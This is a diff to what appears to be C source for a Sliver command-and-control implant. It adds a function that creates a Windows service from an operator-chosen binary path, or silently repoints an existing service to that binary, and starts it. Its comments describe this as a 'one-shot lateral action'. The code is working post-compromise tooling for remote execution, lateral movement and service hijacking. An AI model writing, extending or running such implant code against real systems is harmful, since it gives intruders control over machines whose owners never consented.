@@ -170,6 +170,65 @@ int sliver_service_start(const char *name) {
   return rc;
 }
 
+
+/* v0.22 StartServiceReq: create the service with the operator's BinPath (or repoint an
+ * existing one) and start it. SERVICE_DEMAND_START keeps the box from starting it again on
+ * reboot, which is what the reference does for a one-shot lateral action. */
+int sliver_service_create_start(const char *name, const char *bin_path, const char *args,
+                                const char *description) {
+  SC_HANDLE scm;
+  SC_HANDLE svc = NULL;
+  char cmdline[1024];
+  int rc = -1;
+
+  if (name == NULL || name[0] == 0 || bin_path == NULL || bin_path[0] == 0) {
+    return -1;
+  }
+  if (args != NULL && args[0] != 0) {
+    (void)snprintf(cmdline, sizeof(cmdline), "\"%s\" %s", bin_path, args);
+  } else {
+    (void)snprintf(cmdline, sizeof(cmdline), "\"%s\"", bin_path);
+  }
+  scm = OpenSCManagerA(NULL, NULL, SC_MANAGER_CREATE_SERVICE);
+  if (scm == NULL) {
+    LOG_DEBUG("services: OpenSCManager(create) failed (%lu)", (unsigned long)GetLastError());
+    return -1;
+  }
+  svc = CreateServiceA(scm, name, name, SERVICE_ALL_ACCESS, SERVICE_WIN32_OWN_PROCESS,
+                       SERVICE_DEMAND_START, SERVICE_ERROR_NORMAL, cmdline, NULL, NULL, NULL, NULL,
+                       NULL);
+  if (svc == NULL && GetLastError() == ERROR_SERVICE_EXISTS) {
+    /* Already there: repoint it at the new binary so the operator's intent wins. */
+    svc = OpenServiceA(scm, name, SERVICE_START | SERVICE_CHANGE_CONFIG | SERVICE_QUERY_STATUS);
+    if (svc != NULL) {
+      if (!ChangeServiceConfigA(svc, SERVICE_NO_CHANGE, SERVICE_DEMAND_START, SERVICE_NO_CHANGE,
+                                cmdline, NULL, NULL, NULL, NULL, NULL, NULL)) {
+        LOG_DEBUG("services: ChangeServiceConfig(%s) failed (%lu)", name,
+                  (unsigned long)GetLastError());
+      }
+    }
+  }
+  if (svc != NULL) {
+    if (StartServiceA(svc, 0, NULL)) {
+      rc = 0;
+    } else if (GetLastError() == ERROR_SERVICE_ALREADY_RUNNING) {
+      rc = 0;
+    } else {
+      LOG_DEBUG("services: StartService(%s) failed (%lu)", name, (unsigned long)GetLastError());
+    }
+    if (description != NULL && description[0] != 0) {
+      SERVICE_DESCRIPTIONA desc;
+      desc.lpDescription = (LPSTR)description;
+      (void)ChangeServiceConfig2A(svc, SERVICE_CONFIG_DESCRIPTION, &desc);
+    }
+    (void)CloseServiceHandle(svc);
+  } else {
+    LOG_DEBUG("services: CreateService(%s) failed (%lu)", name, (unsigned long)GetLastError());
+  }
+  (void)CloseServiceHandle(scm);
+  return rc;
+}
+
 int sliver_revert_to_self(void) { return RevertToSelf() ? 0 : -1; }
 
 
